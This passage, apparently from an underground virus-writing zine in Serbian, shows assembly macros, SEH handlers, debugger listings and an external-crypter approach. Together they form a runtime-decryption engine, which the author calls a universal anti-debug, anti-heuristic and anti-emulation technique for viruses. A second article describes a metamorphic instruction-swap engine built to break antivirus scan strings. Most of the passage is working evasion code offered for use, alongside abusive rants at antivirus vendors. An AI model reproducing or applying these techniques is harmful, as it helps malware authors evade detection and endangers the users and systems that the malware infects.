+       00401051   . 8B6424 08      MOV ESP,DWORD PTR SS:[ESP+8] 
+       00401055   . EB 0C          JMP SHORT makro2.00401063 
+       00401057  /$ 33D2           XOR EDX,EDX 
+       00401059  |. 64:FF32        PUSH DWORD PTR FS:[EDX] 
+       0040105C  |. 64:8922        MOV DWORD PTR FS:[EDX],ESP 
+       0040105F  |. 33C0           XOR EAX,EAX 
+       00401061  |. 8900           MOV DWORD PTR DS:[EAX],EAX 
+       00401063  |> 33D2           XOR EDX,EDX 
+       00401065  |. 64:8F02        POP DWORD PTR FS:[EDX] 
+       00401068  |. 5A             POP EDX 
+       00401069  |. CC             INT3 
+       0040106A  |. E8 0A000000    CALL makro2.00401079 
+       0040106F  |. CC             INT3 
+       00401070  |. 6A 00          PUSH 0                                   ; /ExitCode = 0 
+       00401072  |. CC             INT3                                     ; | 
+       00401073  \. E8 4F000000    CALL <JMP.&KERNEL32.ExitProcess>         ; \ExitProcess 
+       00401078     CC             INT3 
+       00401079   $ 9C             PUSHFD 
+       0040107A   . 9D             POPFD 
+       0040107B   . CC             INT3 
+       0040107C   . 50             PUSH EAX 
+       0040107D   . CC             INT3 
+       0040107E   . EB 08          JMP SHORT makro2.00401088 
+       00401080     CC             INT3 
+       00401081   > 9C             PUSHFD 
+       00401082   . 9D             POPFD 
+       00401083   . CC             INT3 
+       00401084   . 58             POP EAX 
+       00401085   . CC             INT3 
+       00401086   . C3             RETN 
+       00401087     CC             INT3 
+       00401088   > 9C             PUSHFD 
+       00401089   . 9D             POPFD 
+       0040108A   . CC             INT3 
+       0040108B   . B8 DEC0ADDE    MOV EAX,DEADC0DE 
+       00401090   . CC             INT3 
+       00401091   .^EB EE          JMP SHORT makro2.00401081 
+       00401093     CC             INT3 
+
+       i kriptovano i spremno za izvrsavanje : 
+        
+       00401033   . CC             INT3    
+       00401034   . B4 DE          MOV AH,0DE                               ; /Style 
+       00401036   . 12B6 DEFE9EDE  ADC DH,BYTE PTR DS:[ESI+DE9EFEDE]        ; | 
+       0040103C   . 12B6 D8FE9EDE  ADC DH,BYTE PTR DS:[ESI+DE9EFED8]        ; | 
+       00401042   . 12B4DE 12365CD>ADC DH,BYTE PTR DS:[ESI+EBX*8+DE5C3612]  ; | 
+       00401049   ? DEDE           FICOMP ESI                               ;  Illegal use of register 
+       0040104B   . 1236           ADC DH,BYTE PTR DS:[ESI] 
+       0040104D   ? D8DE           FCOMP ST(6) 
+       0040104F   ? DEDE           FICOMP ESI                               ;  Illegal use of register 
+       00401051   . 55             PUSH EBP 
+       00401052   ? BA FAD635D2    MOV EDX,D235D6FA 
+       00401057  /$ ED             IN EAX,DX                                ;  I/O command 
+       00401058  |? 0C BA          OR AL,0BA 
+       0040105A  |? 21EC           AND ESP,EBP 
+       0040105C  |. BA 57FCED1E    MOV EDX,1EEDFC57 
+       00401061  |. 57             PUSH EDI 
+       00401062  |? DEED           FSUBP ST(5),ST 
+       00401064  |? 0C BA          OR AL,0BA 
+       00401066  |? 51             PUSH ECX 
+       00401067  |? DC8412 36D4DED>FADD QWORD PTR DS:[EDX+EDX+DEDED436] 
+       0040106E  |? DE12           FICOM WORD PTR DS:[EDX] 
+       00401070  |. B4 DE          MOV AH,0DE                               ; /ExitCode 
+       00401072  |. 1236           ADC DH,BYTE PTR DS:[ESI]                 ; | 
+       00401074   ? 91             XCHG EAX,ECX 
+       00401075   ? DEDE           FICOMP ESI                               ;  Illegal use of register 
+       00401077   ? DE12           FICOM WORD PTR DS:[EDX] 
+       00401079   $ 9C             PUSHFD 
+       0040107A   . 9D             POPFD 
+       0040107B   . CC             INT3 
+       0040107C   . 8E12           MOV SS,WORD PTR DS:[EDX]                 ;  Modification of segment register 
+       0040107E   . 35 D6129C9D    XOR EAX,9D9C12D6 
+       00401083   . CC             INT3 
+       00401084   . 8612           XCHG BYTE PTR DS:[EDX],DL 
+       00401086   . 1D 129C9DCC    SBB EAX,CC9D9C12 
+       0040108B   . 66:001E        ADD BYTE PTR DS:[ESI],BL 
+       0040108E   ? 73 00          JNB SHORT makro2.00401090 
+       00401090   . 1235 3012C800  ADC DH,BYTE PTR DS:[C81230] 
+       00401096  |? 0000           ADD BYTE PTR DS:[EAX],AL 
+
+        
+SEH se moze i bilo bi ispravno modifikovati ga samo da procesira BREAKPOINT_EXCEPTION,  
+jer ce se desiti da ce ovaj program prilikom debugovanja puci i prostim predavanjem  
+SEHu da ga handluje  imacemo problem u tome sto ce on poceti da dekriptuje  
+instrukcije, medjutim ako mi proverimo da li je rec o breakpointu, (a is debuggera  
+je SEHu predato izvrsavanje zbog Access Violation) nas SEH ce ostati ravnodusan. 
+Prema tome, novi i bolje uradjen SEH ce izgledati ovako: 
+        
+       sehhandle     proc C pException:DWORD, pFrame:DWORD, pContext:DWORD, param:DWORD 
+                            mov    eax, 1 
+                            mov    ebx, pException 
+                            cmp    [ebx.ER_ExceptionCode], EXCEPTION_BREAKPOINT 
+                            jne    __exit_seh 
+                            mov    ebx, pContext 
+                            mov    esi, [ebx.CONTEXT_Eip]                                   
+                      
+       __decrypt:           inc    esi 
+                            xor    byte ptr[esi], 0DEh 
+                            cmp    byte ptr[esi], int3opcode 
+                            jne    __decrypt 
+                                         
+                            mov    ebx, pContext 
+                            inc    [ebx.CONTEXT_Eip]    
+                            xor    eax, eax 
+       __exit_seh:          ret     
+       sehhandle     endp 
+        
+Problemi sa postojecim makro resenjem 
+        
+Ako ste pratili ceo tekst shvatili ste da je ovaj algoritam u sustini los. Kao  
+sto se da videti nas SEH kad god primi int 3h on dekriptuje do sledeceg int 3h,  
+medjutim ako instrukcije nisu kriptovane (recimo drugi poziv nekoj funkciji koja 
+je bila kriptovana) napravice dzumbus, jer ce SEH da dekriptuje dekriptovane  
+instrukcije i pretvoriti ih u bog zna sta. Zbog toga pomenute makroe treba  
+izmeniti kako bi SEH znao da li je iza int 3h dekriptovana ili enkriptovana 
+instrukcija( ili blok instrukcija). U te svrhe sam preradio makroe da ovako izgledaju: 
+        
+       fuck_kav_sophos      macro param 
+                            int    3h 
+                            db     MAGIC_CRYPTED 
+                            param 
+       endm    
+        
+A SEH ce na osnovu db koji se nalazi posle int 3h znati da li da dekriptuje ili 
+samo da prebaci eip na instrukciju.  
+Novi preradjeni SEH ce izgledati ovako: 
+        
+       sehhandle     proc C pException:DWORD, pFrame:DWORD, pContext:DWORD, param:DWORD 
+                            mov    eax, 1 
+                            mov    ebx, pException        
+       __check_break:       cmp    [ebx.ER_ExceptionCode], EXCEPTION_BREAKPOINT 
+                            jne    __exit_seh 
+                            mov    ebx, pContext 
+                            mov    esi, [ebx.CONTEXT_Eip]                                   
+                            cmp    byte   ptr[esi+1], MAGIC_CRYPTED 
+                            je     __execute 
+       __decrypt:           inc    esi 
+                            xor    byte ptr[esi], XOR_KEY 
+                            cmp    byte ptr[esi], int3opcode 
+                            jne    __decrypt 
+                                         
+       __execute:           mov    ebx, pContext 
+                            add    [ebx.CONTEXT_Eip],2 
+                         
+                            xor    eax, eax 
+       __exit_seh:          ret     
+       sehhandle     endp 
+        
+Prvo proveravamo da li je rec o EXCEPTION_BREAKPOINT, ako jeste moramo proveriti 
+da li je instrukcija kriptovana ili nije to cinimo prostim proveravanjem za 
+bajtom koji sledi int 3h instrukciju. Na taj nacin omogucavamo dupli prelaz preko  
+enkriptovanih instrukcija. Takodje morate voditi racuna sta postavljate za  
+MAGIC_CRYPTED jer pod nekim nerazjsanjenim okolnostima OllyDbg moze da prebaci  
+izvrsavanje SEH i da se sve lepo dekritptuje i posle sa CTRL-A da analizira  
+dekriptovani kod i dobijemo prave instrukcije. Naime, ja sam kao MAGIC_CRYPTED 
+koristio 0ADh sto je ekvivalentno sa lodsd (1 byteduga instrukcija), kako bi  
+zeznuli ovaj, jos meni, nejasan nacin predavanja exceptiona kodu mozemo se koristi  
+znanjem koje smo stekli analizirajuci format instrukcija na IA32. Moj predlog je 
+koriscenje sledecih MAGIC_CRYPTED : 81h -> mov reg/mem, imm32 sto moze da 
+konstruise instrukciju od 11byte u zavisnosti od modrm 
+F7 i F6 -> mogu biti test/neg/not/div i jos instrukcija u zavisnosti od opcode  
+           polaj u modr/m 
+D7-DF -> ovo su instrukcije koje predstavljau FPU i pracene su sa mod/rm znaci 
+         min 2 byte 
+0F    -> prefix za instrukcije ciji je opcode 2 byte + modr/m ako se ne varam u  
+         ovo potpadaju i vecina mmx instrukcije i jos gomila drugih koje nisam 
+         ispitao praveci moj LDEx86. 
+
+Kriptujmo sve u kodu. 
+        
+Sigurno ste primetili da dosadasnje resenje ima jedan mali nedostatak, a to je 
+da se prvi int 3h vidi, odnosno ostaje gola instrukcija. Da bi prevaziso ovaj  
+problem posluzio sam se postavljanjem TRAP flaga u Eflags kako bi znao kad da  
+dekriptujem prvi int 3h. Postavljanjem TRAP flaga omogucavamo da procesor generise  
+exception posle izvrsavanja jedne instrukcije. Trap flag se moze lako postaviti 
+sledecim makro-om. 
+        
+       fuck_kav_sophos_trap        macro 
+                            pushf 
+                            or     dword ptr[esp], 100h 
+                            popf 
+                            jmp    $+2 
+       endm 
+        
+jmp $+2 je instrukcija koja nece biti tracovana posle postavljanja TRAP flaga i  
+zato skacemo na sledecu instrukciju, koja je u sustini kriptovani int 3h, tako  
+da ce se exception predati nasem SEHu i nama ostaje samo da dekriptujemo 1byte 
+(int 3h) na koji EIP pokazuje, da ocistimo TRAP flag (za svaki slucaj iako ga  
+seh cisti) i da nastavimo izvrsavanje koda odande gde smo i stali. Posle toga ce  
+se pozivati SEH za breakpoint i idemo, dekriptujemo sve zivo po vec izlozenom 
+modelu. Novi SEH i kod snippet izgledaju ovako : 
+        
+       __go:                fuck_kav_sophos_trap 
+
+       __fuck_kav_sophos:   fuck_kav_sophos <call       __anti_emulation> 
+                            fuck_kav_sophos <call       __anti_emu_msg> 
+       ... 
+       sehhandle     proc C pException:DWORD, pFrame:DWORD, pContext:DWORD, param:DWORD 
+                            mov    eax, 1 
+                            mov    ebx, pException 
+                            cmp    [ebx.ER_ExceptionCode], EXCEPTION_SINGLE_STEP 
+                            jne     __check_break 
+                            mov    ebx, pContext 
+                            and    [ebx.CONTEXT_EFlags], 0FFFFFEFFh 
+                            mov    esi, [ebx.CONTEXT_Eip] 
+                            xor    byte ptr[esi], XOR_KEY 
+                            xor    eax, eax 
+                            jmp    __exit_seh 
+       __check_break:       cmp    [ebx.ER_ExceptionCode], EXCEPTION_BREAKPOINT 
+                            jne    __exit_seh 
+                            mov    ebx, pContext 
+                            mov    esi, [ebx.CONTEXT_Eip]                                   
+                            cmp    byte   ptr[esi+1], MAGIC_CRYPTED 
+                            je     __execute 
+       __decrypt:           inc    esi 
+                            xor    byte ptr[esi], XOR_KEY 
+                            cmp    byte ptr[esi], int3opcode 
+                            jne    __decrypt 
+                                         
+       __execute:           mov    ebx, pContext 
+                            add    [ebx.CONTEXT_Eip],2 
+                         
+                            xor    eax, eax 
+       __exit_seh:          ret     
+       sehhandle     endp 
+        
+Medjutim kad ovo radimo mi zelimo da izbegnemo da se nas kod unutar samog sebe  
+enkriptuje. E zato sam ja pribegao pisanju spoljnjeg kriptera u C koji ce sav 
+posao odraditi za nas. Problem je kako naci gde pocinje, a gde se zavrsava kod  
+koji hocemo da kriptujemo. Nista lakse, ubacimo stringove u kod koje ce nas  
+program traziti i kako ce znati odakle, dokle da kriptuje. Primer: 
+        
+                            jmp    __go                 
+                            db     "ENCRYPT",0                      
+       __go:                fuck_kav_sophos_trap 
+
+       __fuck_kav_sophos:   fuck_kav_sophos <call       __anti_emulation> 
+       ... 
+       __end_fuck_kav_sophos: 
+                            db     "ENDENCRYPT",0 
+                             
+Sad je potrebno samo napisati program koji ce traziti ova dva stringa u EXE fajlu  
+i kriptovati izmedju njih sve sto nadje. Evo kako izgleda deo koda kriptovan preko  
+spoljnjeg kriptera: 
+        
+       00401011   . EB 08          JMP SHORT makro6.0040101B 
+       00401013     FF             DB FF 
+       00401014     FF             DB FF 
+       00401015     FF             DB FF 
+       00401016     FF             DB FF 
+       00401017     FF             DB FF 
+       00401018     FF             DB FF 
+       00401019     FF             DB FF 
+       0040101A     FF             DB FF 
+       0040101B   > 9C             PUSHFD 
+       0040101C   . 810C24 0001000>OR DWORD PTR SS:[ESP],100 
+       00401023   . 9D             POPFD 
+       00401024   . EB 00          JMP SHORT makro6.00401026 
+       00401026   > 1273 36        ADC DH,BYTE PTR DS:[EBX+36] 
+       00401029   . 52             PUSH EDX 
+       0040102A     DE             DB DE 
+       0040102B     DE             DB DE 
+       0040102C     DE             DB DE 
+       0040102D     12             DB 12 
+       0040102E     73             DB 73                                    ;  CHAR 's' 
+       0040102F     36             DB 36                                    ;  CHAR '6' 
+       00401030     47             DB 47                                    ;  CHAR 'G' 
+       00401031     DE             DB DE 
+       00401032     DE             DB DE 
+       00401033     DE             DB DE 
+       00401034     12             DB 12 
+       00401035     73             DB 73                                    ;  CHAR 's' 
+       00401036     B4             DB B4 
+       00401037     DE             DB DE 
+       00401038     12             DB 12 
+       00401039     73             DB 73                                    ;  CHAR 's' 
+       0040103A     B6             DB B6 
+       0040103B   . DEFE9EDE       DD DE9EFEDE 
+       0040103F     12             DB 12 
+       00401040     73             DB 73                                    ;  CHAR 's' 
+       00401041     B6             DB B6 
+       00401042   . D8FE9EDE       DD DE9EFED8 
+       00401046     12             DB 12 
+       ... 
+        
+Kao sto se vidi na 00401013, sam umesto ENCRYPT,0 stavio 0xFF da eliminisem taj  
+string, dakle preskacemo kod enkripcije duzinu stringa + duzinu fuck_kav_sophos_trap  
+i kriptujemo sve do stringa ENDENCRYPT i imamo lepo kriptovan kod koji ce malo  
+izludjivati AV kompanije kod dekriptovanja istog. Svakako da je moguce uraditi  
+bolju dekripciju/enkripciju, menjati kljuceve od generacije do generacije virusa, 
+menjati MAGIC_CODE izmedju int 3h, instrukcije, itd itd. Prilikom implementiranja  
+ovog u virus nema nekih problema, mozda deluje komplikovano, ali jedino sto moze  
+biti komplikovano u ovom slucaju je pisanje ovakvog virusa ako mislite da  
+koristite ovako duga imena za makro. Ostalo je pickin dim, ako uspem da zavrsim  
+virus koji ovo koristi do sledeceg ph zine, svakako cete citati o tome :) 
+        
+Uz ovaj tekst su prilozeni makro*.asm koje sam koristio, kao i runtime.c za  
+spoljnju enkripciju poslednjeg od ovih makro*.asm, mislim da je makro6.asm u  
+pitanju, no sve zavisi od naseg dragog urednika kako ce sve to svrstati :) 
+
+Neke lude ideje 
+        
+Kao sto vidite ideja nije losa, ali mozemo da generisemo kod sledeceg oblika u  
+virusu: 
+        
+       poly-dekriptor [KRIPTOVAN          CEO                  VIRUS                       ] 
+       poly-dekriptor [dekriptovan deo virusa][OSTATAK KRIPTOVAN                           ] 
+       poly-dekriptor [dekriptovan deo virusa][dekriptovan drugi deo][KRIPTOVANO           ] 
+       poly-dekriptor [dekriptovan deo virusa][dekriptovan drugi deo][dekriptovan ostatak  ] 
+        
+A u okviru svakog od njih mozemo dekriptovati preko runtime. Recimo imamo dobar 
+poly engin koji dekriptuje jedan deo virusa koji, recimo nalazi sve APIje, zatim 
+postavljamo SEH sa drugim kljucem koji ce @ runtime dekriptovati drugi deo virusa 
+koji je zaduzen za infekciju i onda, recimo, na kraju dekriptujemo @ runtime deo  
+virusa koji skace na host i slicno. 
+        
+Mislim sad sve ostaje na necijoj masti, granice za koriscenje ovakvih trikova su 
+nepredvidive. Jednom recju, ovo je jako mocna tehnika ako ovladate njome... I da  
+kazem opet, ovo je univerzalna ANTI-* tehnika (anti-debug, anti-heuristik,  
+anti-emulation) na koju AV software nije spreman trenutno, ali ko zna, mozda  
+jednog dana ojacaju svoje sugave programe... 
+        
+Meni se trenutno u glavi motaju razne ideje po ovom pitanju, ali sta da radim,  
+smrtnik sam i nemogu sve da ih sprovedem u delo, but who knows, maybe some day :)) 
+
+Nacin Debugovanja engina u pocetku 
+        
+Eh, ovo je bilo najteze u pocetku, jedini nacin jeste da debugujete u glavi, da  
+znate sta hocete od koda, moj savet je da uradite samo kod koristeci ove makro  
+i da ubacite SEH bez enkripcije i dekripcije u debugger i da sa single-stepom  
+pratite kako i sta kod radi, barem sam ja tako nasao vecinu bugova u ovom enginu 
+i sad vam prezentujem finalnu verziju celog engina prateci korake 
+koje sam ja proso u njegovom razvoju. 
+        
+        
+Zavrsne reci 
+        
+Ahhhh ta runtime dekripcija, boze mogu samo da zamislim nekog mazohistu koji  
+cita ovakav kod pokusavajuci da provali sta on odista radi. Moguce je normalno  
+provaliti sta radi, ali je to malo teze  uraditi. 
+            
+Pa Kaspersky i ostali govnari iz AV kompanija (F-Secure i NOD32 ne spadaju u ovu 
+grupu) mozete da ga duvate pred novim idejama... Zao mi je sto ne mogu vise da se  
+bavim ovim, jer imam obaveze, ali dobro dajem ideje pa nek AV kompanije rade malo,  
+a ne samo da se reklamiraju, majku im jebem, sugavu. Najgori dzabalebarosi, samo 
+sede i kaplju im pare. PA NE MOZE TO TAKO, JA RADIM ZA SVOJ HLEB, 
+IMA I VI DA RADITE MATER VAM JEBEM. 
+
+Prilozeni fajlovi: 
+  runtime.asm - manuelna redirekcija jcc/jmp/call (short relative) 
+  makro.asm   - lak za razumevanje koristi makroe i enkripciju u sebi (mali i jasan primer) 
+  makro2.asm  - demonstrira enkripciju u sebi i skakanje po kriptovanom kodu 
+  makro3.asm  - finalna verzija koja radi sve o cemu sam pricao 
+  runtime.c   - spolnji kripter za makro3.asm, sintaksa "runtime.exe makro3.exe" 
+        
+Svi ovi kodovi su pisani u tasm32/bcc32  
+        
+                                               deroko[at]gmail[dot]com  
+                                          http://deroko.headcoders.net 
+                                                                
+<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<< 
+
+        
+                   Meta-Swap-Engine iliti MSE (Mico$hit engin) 
+                            
+                                                                
+        
+Teorija i logika MSE engina 
+        
+MSE je nastao kao reakcija na nacin kojim AV kompanije detektuju moj blackhand.w32. 
+blackhand.w32 je imao lep polimorfni dekriptor koji je bio samo tu da slomije  
+scan stringove. Medjutim AV kompanije su pametnije nego sto sam ja bio :) Naime  
+njihov algoritam za detekciju virusa je sledeci: 
+1. Pustiti da se virus dekriptuje 
+2. Skenirati za dekriptovanim kodom (jer se on ne menja) 
+        
+Dakle sav moj rad oko polimorfnog engina je pao u vodu. Postavlja se pitanje dakle, 
+kako ibzeci scan stringove. Tu postoje u nacelu dva odgovora. 
+
+1. napisati metamorfni kod kao sto je recimo MetaPHOR 
+2. napiasti swap engin koji ce menjati instrukcije koje se dosta pojavljuju u kodu 
+        
+Prvo resenje je neprihvatljivo, jer je mnogo tesko napisati ga i ja jednostavno 
+nemam ideju kako da pocnem sa tim. Tako da mi je ovo resenje otpalo odmah na 
+pocetku, kao nemoguce (moguce ali treba dosta vremena, a kako vremena nemam, a  
+vec smo na pragu 64bitne arhitekture opredelio sam se za  
+drugo resenje). 
+        
+Drugo resenje je daleko prihvatljivije jer lako mozemo lomiti scan stringove sa 
+modifikovanjem odredjenih instrukcija koje su veoma ceste, a koje se lako mogu  
+prepistai u ekvivalentne instrukcije. 
+Kao sto je : 
+              mov    eax, ebx      u      push   ebx 
+                                          pop    eax 
+i slicne. 
+Naime buduci da su instrukcije veoma cesto koriscene mozemo lako napisati engin 
+koji ce to modifikovati. U konkretnom slucaju, moramo dakle da znamo duzinu  
+instrukcija i da proverimo MOD 2gog bajta instrukcije mov kako bi znali da je  
+rec o register u register. Ako pak naletimo na push register, moramo proveriti  
+da li je sledeca instrukcija pop register i na taj nacin znati da li push/pop  
+register mozemo zameniti sa mov reg1/reg2. Ali takodje i sam mov reg1/reg2 je  
+polimorfan jer ga mozemo zameniti sa mov reg2/reg1 i promeniti d bit u prvom bajtu  
+opcode-a. To je slucaj sa vecinom instrukcija koja imaju odnos reg/reg. 
+Za ovo cu vas uputiti na jedan divan clanak koji postoji u 29a casopisu (Reference) 
+        
+Kod kodiranja ovog engina moramo znati koje su instrukcije ekvivalenti sa kojima.  
+Ja cu ovde izloziti sta je moj engin u mogucnosti da menja i kako ga koristiti.  
+Jer objasnjenje engina nije lako uopste i moram priznati da sam vise puta gledao  
+Intel Developers Manual Volum 2 kako bi znao sta, gde i kako... + onaj tekst iz  
+29a koji sadrzi sve to samo malo uprosceno. 
+        
+Naime prvo krecemo od test/or koji se javljaju posle poziva funkcija i kojima  
+proveravamo da li je funkcija uspela ili nije. Buduci da se oni mahom kosite  
+posle poziva APIja odlucio sam da njih mutiram i menjam. Duzina im je ista, a  
+ono sto moramo proveriti jeste da li se ispred test/or nalazi call i onda ga  
+mutirati. Tako da ce nas kod posle mutacije izgledati nesto ovako: 
+        
+        Nece biti menjano             Ovo ce se pormeniti   u   ovo i obrnuto 
+        ~~~~                          ~~~~                      ~~~~ 
+           |                            |                         | 
+           V                            V                         V 
+           +---------------+           +-----------------+      +----------------+      
+           | call api      |           | call api        |      | call api       | 
+           | mov ecx, ebx  |           | test eax, eax   |      | or  eax, eax   | 
+           | test eax, eax |           | jz  $+12345678h |      | jz $+12345678h | 
+           +---------------+           +-----------------+      +----------------+ 
+                 
+Kao sto vidimo prvi slucaj se nece promeniti jer ispred test eax, eax imamo  
+instrukciju mov. Naime ovo bi mogli da mutiramo ako bi gledali da li instrukcije 
+iza call a ispred test ne koriste register koji mi koristimo za test/or i na taj 
+nacin i to mutirati, ali to je malo slozenije i zahteva mnogo vise kodiranja, a  
+ja sam hteo samo da lomim scan stringove. 
+        
+Takodje engin je sposoban da mutira lodsd/stosb jer su oni veoma cesto korisceni  
+u virusima. To mu dodje ovako 
+        
+       lodsd                mov    eax, dword ptr[esi] 
+                            add    esi, 4 
+        
+       stosd                mov    dword ptr[edo], eax 
+                            add    edi, 4 
+        
+Jedini problem ovde je sto je lodsd 1 byte, a njegov ekvivalent je malo duzi.  
+Zato ja i korsitim sledece makroe u virusu (u prvoh generaciji, s mogucnoscu da 
+se sve vrati na staro u nekoj drugoj generaciji) 
+        
+       @lodsd macro 
+              lodsd 
+              db 5 dup(90h) 
+       endm 
+
+       @stosd macro 
+              stosd 
+              db 5 dup(90h) 
+       endm 
+        
+Dakle umesto u kodu da korisitmo lodsd/stosd mi cemo koristiti @lodsd/@stosd  
+kako bi kasnije mogli da ih mutiramo u njihove ekvivalente i obrnuto. 
+        
+Takodje jedna od veoma cesto koriscenih instrukcija je kombinacija pushad/popad.  
+One su malo komplikovanije nego sto na prvi pogled izgleda. Naime problem je sa 
+pushad koji mozemo prepisati kao gomilu pusheva. Ali trik je u tome da ako guramo 
+registre po redu kako to pushad radi dolazimo na jedan mali problem. Naime pushad  
+kad gurne esp na stack zajedno sa ostalim registrima stavlja adresu esp u trenutku  
+poziva instrukcije, a ne adresu esp koja se dobije posle guranja 
+       eax, ecx, edx, ebx. Slikovito: 
+       push   eax                  pushad 
+       push   ecx 
+       push   edx 
+       push   ebx 
+       push   esp 
+       push   ebp 
+       push   esi 
+       push   edi 
+Ako pravimo gomilu pusheva moramo modifikovati sacuvani esp da pokazuje na stack  
+pre nego sto je doslo do push eax. Na nasu srecu Jacky Qwerty je ovaj posao odradio 
+za nas u njegovim cuvenim include fajlovima za tasm koji su must-have za pisanje 
+virusa. Dakle pushad mozemo zameniti sa ovim: 
+       push   eax                   
+       push   ecx 
+       push   edx 
+       push   ebx 
+       push   esp 
+       push   ebp 
+       push   esi 
+       push   edi 
+       [esp.Pushad_eax],10h ; (16 decimalno = 4 registra od po 4 byte) 
+        
+I tako konstuisemo pushad kroz gomilu pusheva. No ako bi znali da posle pushad  
+modifikovanog kroz pusheve ide popad takodje modifikovan kroz popove onda ne bi 
+morali da menjamo sacuvani esp. No posto mi menjamo instrukcije na
+
+principu  
+slucajnog broja, mi ne mozemo znati da li iza gomile pusheva imamo popad ili  
+popad kao gomilu pop-ova. Situacija sa popad je mnogo laksa i tu samo generisemo  
+gomilu popova s tim sto ne pravimo pop esp vec pop ebx ili pop ecx ili pop edx  
+jer ce se esp sam namestiti kad popnemo poslednji register koji je sacuvan. 
+Tako da opet idemo sa makroima ovde, umesto pushad/popad koristimo @pushad/@popad 
+       @pushad macro 
+              pushad 
+              db 15 dup(90h) 
+       endm 
+
+       @popad macro 
+              popad 
+              db 7 dup(90h)     
+       endm 
+        
+Zatim prelazimo na 2 byte duge i 1 byte duge instrukcije koje koriste registre. 
+Razmislimo sta je najcesce koriceno u virusu ili uopste u nekom kodu... 
+       xor    reg/reg       i      mov    reg/reg 
+        
+xor se koristi za postavljanje registra na 0, dakle to mozemo modifikovati da  
+izgleda ovako: 
+       xor    reg/reg       =      sub    reg/reg 
+E tako cemo i da mutiramo kod, po tom principu, ako xor radi sa 2 ista registra, 
+mozemo ga zameniti sa sub 2 ista registra i obrnuto, duzina instrukciaj je 2 i  
+nema potrebe koristiti neki makro koji ce da popuni prazan prostor (takozvani pading). 
+        
+Takodje mov reg/reg moze biti zamenjeno sa push/pop kombinacijom registra,  
+duzina mov u push/pop kombinacije je 2 byte znaci ni ovde ne treba pading. 
+        
+Dakle ovaj kod je u mogucnosti da mutira push/pop mov reg/reg i xor/sub reg/reg  
+na ovaj nacin:        
+
+       1.generacija         2.generacija                  3.generacija         4.generacija 
+       ____________         ____________                  ____________         ____________  
+       mov eax, ebx         push  ebx                     mov eax, ebx         mov eax, ebx  
+       xor eax, eax         pop ebx                       sub eax, eax         sub eax, eax 
+       push ecx             xor eax, eax                  mov edx, ecx         push ecx 
+       pop  edx             mov edx, ecx                                       pop edx 
+        
+i tako dalje i tako dalje, ako ovom dodamo i pushad/popad i lodsd/stosd i test/or 
+mozemo da dobijemo lep meta kod koji ce lepo moci da mutira kroz svoj zivot. 
+Da ga ne tupim vise, idemo sa jednim primerom iz debugera da vidite kako to izgleda 
+u praksi. 
+        
+       00401000 >/$ B9 54000000    MOV ECX,54 
+       00401005  |. 51             PUSH ECX                                 ; /Arg2 => 00000054 
+       00401006  |. 68 10104000    PUSH zine.00401010                       ; |Arg1 = 00401010 
+       0040100B  |. E8 54000000    CALL zine.00401064                       ; \zine.00401064 
+       00401010  |. 60             PUSHAD 
+       00401011  |. 90             NOP 
+       00401012  |. 90             NOP 
+       00401013  |. 90             NOP 
+       00401014  |. 90             NOP 
+       00401015  |. 90             NOP 
+       00401016  |. 90             NOP 
+       00401017  |. 90             NOP 
+       00401018  |. 90             NOP 
+       00401019  |. 90             NOP 
+       0040101A  |. 90             NOP 
+       0040101B  |. 90             NOP 
+       0040101C  |. 90             NOP 
+       0040101D  |. 90             NOP 
+       0040101E  |. 90             NOP 
+       0040101F  |. 90             NOP 
+       00401020  |. B8 13204000    MOV EAX,zine.00402013 
+       00401025  |. 8BF0           MOV ESI,EAX 
+       00401027  |. 8BFE           MOV EDI,ESI 
+       00401029  |. AD             LODS DWORD PTR DS:[ESI] 
+       0040102A  |. 90             NOP 
+       0040102B  |. 90             NOP 
+       0040102C  |. 90             NOP 
+       0040102D  |. 90             NOP 
+       0040102E  |. 90             NOP 
+       0040102F  |. AB             STOS DWORD PTR ES:[EDI] 
+       00401030  |. 90             NOP 
+       00401031  |. 90             NOP 
+       00401032  |. 90             NOP 
+       00401033  |. 90             NOP 
+       00401034  |. 90             NOP 
+       00401035  |. 33C0           XOR EAX,EAX 
+       00401037  |. 33DB           XOR EBX,EBX 
+       00401039  |. 33D2           XOR EDX,EDX 
+       0040103B  |. B8 00204000    MOV EAX,zine.00402000                    ;  ASCII "y0 My nIgGaZ" 
+       00401040  |. BB 0D204000    MOV EBX,zine.0040200D                    ;  ASCII "hello" 
+       00401045  |. 8BF0           MOV ESI,EAX 
+       00401047  |. 8BFB           MOV EDI,EBX 
+       00401049  |. 52             PUSH EDX                                 ; /Style => MB_OK|MB_APPLMODAL 
+       0040104A  |. 57             PUSH EDI                                 ; |Title => "hello" 
+       0040104B  |. 56             PUSH ESI                                 ; |Text => "y0 My nIgGaZ" 
+       0040104C  |. 52             PUSH EDX                                 ; |hOwner => NULL 
+       0040104D  |. E8 07050000    CALL <JMP.&USER32.MessageBoxA>           ; \MessageBoxA 
+       00401052  |. 0BC0           OR EAX,EAX 
+       00401054  |. 61             POPAD 
+       00401055  |. 90             NOP 
+       00401056  |. 90             NOP 
+       00401057  |. 90             NOP 
+       00401058  |. 90             NOP 
+       00401059  |. 90             NOP 
+       0040105A  |. 90             NOP 
+       0040105B  |. 90             NOP 
+       0040105C  |. 33F6           XOR ESI,ESI 
+       0040105E  |. 56             PUSH ESI                                 ; /ExitCode => 0 
+       0040105F  \. E8 FB040000    CALL <JMP.&KERNEL32.ExitProcess>         ; \ExitProcess 
+
+       I posle to dodje ovako nesto -> 
+        
+       00401000 >/$ B9 54000000    MOV ECX,54 
+       00401005  |. 51             PUSH ECX                                 ; /Arg2 => 00000054 
+       00401006  |. 68 10104000    PUSH zine.00401010                       ; |Arg1 = 00401010 
+       0040100B  |. E8 54000000    CALL zine.00401064                       ; \zine.00401064 
+       00401010  |. 50             PUSH EAX 
+       00401011  |. 51             PUSH ECX       
+       00401012  |. 52             PUSH EDX 
+       00401013  |. 53             PUSH EBX 
+       00401014  |. 54             PUSH ESP 
+       00401015  |. 55             PUSH EBP 
+       00401016  |. 56             PUSH ESI 
+       00401017  |. 57             PUSH EDI 
+       00401018  |. 834424 0C 10   ADD DWORD PTR SS:[ESP+C],10 
+       0040101D  |. 90             NOP 
+       0040101E  |. 90             NOP 
+       0040101F  |. 90             NOP 
+       00401020  |. B8 13204000    MOV EAX,zine.00402013 
+       00401025  |. 50             PUSH EAX 
+       00401026  |? 5E             POP ESI 
+       00401027  |. 56             PUSH ESI 
+       00401028  |? 5F             POP EDI 
+       00401029  |. 8B06           MOV EAX,DWORD PTR DS:[ESI] 
